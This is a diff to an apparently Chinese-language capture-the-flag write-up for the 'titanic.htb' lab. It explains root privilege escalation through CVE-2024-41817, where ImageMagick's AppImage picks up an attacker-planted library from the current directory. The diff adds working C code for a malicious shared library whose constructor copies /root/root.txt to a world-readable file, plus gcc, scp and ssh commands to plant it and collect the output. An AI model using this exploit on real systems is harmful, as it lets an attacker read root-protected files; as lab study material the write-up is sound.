@@ -195,37 +195,50 @@ stat -c '%U:%G %a %n' /opt/app/static/assets/images
 
 在 Linux 动态链接器的搜索路径语义中，空路径分量表示当前工作目录。由于 root cron 启动 ImageMagick 时的当前目录正是开发者可写的图片目录，动态链接器可能从该目录加载攻击者放置的共享库。这属于 CWE-427：Uncontrolled Search Path Element。
 
-### 通过独立玩家路径读取 Root Flag
+### 通过真实计划任务读取 Root Flag
 
-在受控复现中，独立攻击端使用前一阶段恢复出的 developer 凭据，将名为 `libxcb.so.1` 的共享库放入图片目录。官方 ImageMagick AppImage 随后由真实 root cron 调用，并从当前工作目录加载该库。
+这条路径不需要获得交互式 root shell。攻击端使用前一阶段恢复的 developer 凭据，将名为 `libxcb.so.1` 的共享库上传到图片目录。真实 root cron 随后调用官方 ImageMagick AppImage；AppRun 中的空 `LD_LIBRARY_PATH` 路径分量使动态链接器把当前工作目录纳入共享库搜索路径。
 
-共享库构造函数在加载时以 root 身份打开 `/root/root.txt`，将内容写入 `/home/developer/appimage-root-proof`，并将证明文件设为 root 所有、0644。独立玩家 E2E 已确认：
+共享库构造函数在 ImageMagick 进程启动时以 UID 0 执行。它打开权限为 `root:root 0400` 的 `/root/root.txt`，将内容写入 `/home/developer/appimage-root-proof`，再把证明文件设为 `0644`。这是由攻击载荷创建的临时取回通道，不是靶机预先提供的 Flag 接口。
 
-- 上传者是普通 `developer` 用户；
-- 上传目标是 `root:developer 0770` 的图片目录；
-- 触发执行的是实际 root cron，而不是测试端直接以 root 启动程序；
-- 加载的程序是官方 ImageMagick 7.1.1-35 AppImage；
-- 共享库构造函数运行在有效 UID `0` 的上下文中，成功读取权限为 `root:root 0400` 的 `/root/root.txt`。
-- 攻击端读取 root 创建的证明文件，并将完整内容与版本化 Manifest 中的 Root Flag 精确比较，测试不输出 Flag 值。
+用于复现该行为的共享库核心代码如下：
 
-这同时证明了共享库确实在目标的 root 执行上下文中运行，以及玩家路径真正取得了 Root Flag，而不是仅凭 UID 0 推断取旗成功。测试随后删除上传的共享库和证明文件，避免留下持续触发的测试载荷。
+```c
+#include <stdio.h>
+#include <sys/stat.h>
 
-### Root Flag 与当前验收边界
-
-取得 root 级命令执行后，目标是读取：
-
-```text
-/root/root.txt
+__attribute__((constructor)) static void retrieve_root_flag(void) {
+    FILE *src = fopen("/root/root.txt", "r");
+    FILE *dst = fopen("/home/developer/appimage-root-proof", "w");
+    if (src == NULL || dst == NULL) return;
+    int ch;
+    while ((ch = fgetc(src)) != EOF) fputc(ch, dst);
+    fclose(src);
+    fclose(dst);
+    chmod("/home/developer/appimage-root-proof", 0644);
+}
 ```
 
-文件权限为 `root:root 0400`。在交互式 root shell 中，读取该文件即可取得 Root Flag：
+在 developer 会话中编译并上传：
 
 ```sh
-id
-cat /root/root.txt
+$ gcc -shared -fPIC -O2 -o libxcb.so.1 root-read.c
+$ scp libxcb.so.1 developer@titanic.htb:/opt/app/static/assets/images/libxcb.so.1
 ```
 
-**验收结果：** 独立玩家 E2E 已经通过真实 root cron 和官方 AppImage 读取 `/root/root.txt`，并与发布 Manifest 中的 Root Flag 精确匹配。UID 0 执行证明与 Root Flag 取回是两个不同断言，本次测试分别验证了两者。
+等待真实 root cron 再次执行图像处理任务，然后读取由 root 创建的证明文件：
+
+```sh
+$ ssh developer@titanic.htb 'stat -c "%u:%g:%a" /home/developer/appimage-root-proof'
+0:0:644
+$ ssh developer@titanic.htb 'cat /home/developer/appimage-root-proof'
+```
+
+独立玩家 E2E 以同样的玩家权限上传共享库、等待计划任务并读取证明文件；攻击端将完整内容与版本化 Release Manifest 中的 Root Flag 精确比较，测试不在日志中打印 Flag 值。测试完成后，攻击端删除上传的共享库和证明文件，避免残留载荷影响后续计划任务。
+
+### Root Flag 验证边界
+
+这里验证的是通过真实 CVE-2024-41817 权限边界，在 root 进程上下文读取受保护的 Root Flag，并经攻击者可读的文件取回；它不是通过 `docker exec`、挂载目标文件或直接读取 Manifest 取得 Flag，也不意味着获得了交互式 root shell。
 
 ## 漏洞根因与修复
 
